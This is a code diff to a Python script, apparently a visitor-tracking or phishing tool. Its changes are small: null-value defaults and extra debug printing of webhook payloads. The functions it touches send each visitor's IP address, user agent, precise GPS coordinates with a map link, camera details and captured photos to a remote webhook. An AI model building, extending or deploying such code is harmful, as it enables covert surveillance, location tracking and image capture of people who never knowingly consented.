@@ -55,8 +55,10 @@ def post_webhook(payload, files=None):
                 tmp_img.close()
                 cmd += ["-F", f"{name}=@{tmp_img.name};filename={fname}"]
             res = subprocess.run(cmd, capture_output=True, text=True, timeout=15)
-            if res.stdout.strip() not in ("200", "204"):
-                print("webhook status:", res.stdout.strip(), flush=True)
+            code = res.stdout.strip()
+            if code not in ("200", "204"):
+                print("webhook status:", code, flush=True)
+                print("payload:", json.dumps(payload)[:400], flush=True)
             os.unlink(tmp_json.name)
         else:
             cmd = [
@@ -67,30 +69,32 @@ def post_webhook(payload, files=None):
                 "-d", json.dumps(payload)
             ]
             res = subprocess.run(cmd, capture_output=True, text=True, timeout=15)
-            if res.stdout.strip() not in ("200", "204"):
-                print("webhook status:", res.stdout.strip(), flush=True)
+            code = res.stdout.strip()
+            if code not in ("200", "204"):
+                print("webhook status:", code, flush=True)
+                print("payload:", json.dumps(payload)[:400], flush=True)
     except Exception as e:
         print("webhook err:", e, flush=True)
 
 
 def send_hit(ip, ua, path):
     post_webhook({"embeds": [{"title": "Visitor", "fields": [
-        {"name": "IP", "value": ip, "inline": True},
-        {"name": "Path", "value": path, "inline": True},
+        {"name": "IP", "value": ip or "-", "inline": True},
+        {"name": "Path", "value": path or "-", "inline": True},
         {"name": "UA", "value": (ua or "-")[:1000]}
     ], "color": 3498}]})
 
 
 def send_capture(ip, ua, data):
     fields = [
-        {"name": "IP", "value": ip, "inline": True},
+        {"name": "IP", "value": ip or "-", "inline": True},
         {"name": "UA", "value": (ua or "-")[:1000]},
     ]
     if "lat" in data:
         fields.append({"name": "GPS", "value": f'{data["lat"]}, {data["lon"]} (±{data.get("acc", "?")}m)'})
         fields.append({"name": "Maps", "value": f'https://maps.google.com/?q={data["lat"]},{data["lon"]}'})
     else:
-        fields.append({"name": "GPS", "value": data.get("geo", "-")})
+        fields.append({"name": "GPS", "value": data.get("geo", "-") or "-"})
     if data.get("cam"):
         fields.append({"name": "Camera", "value": data["cam"]})
     post_webhook({"embeds": [{"title": "Capture", "fields": fields, "color": 15076673}]})
@@ -98,7 +102,7 @@ def send_capture(ip, ua, data):
 
 def send_photo(ip, ua, name, data):
     payload = {"embeds": [{"title": "Photo", "fields": [
-        {"name": "IP", "value": ip, "inline": True},
+        {"name": "IP", "value": ip or "-", "inline": True},
         {"name": "UA", "value": (ua or "-")[:1000]}
     ], "color": 3066993}]}
     post_webhook(payload, files=[("file", name, data)])
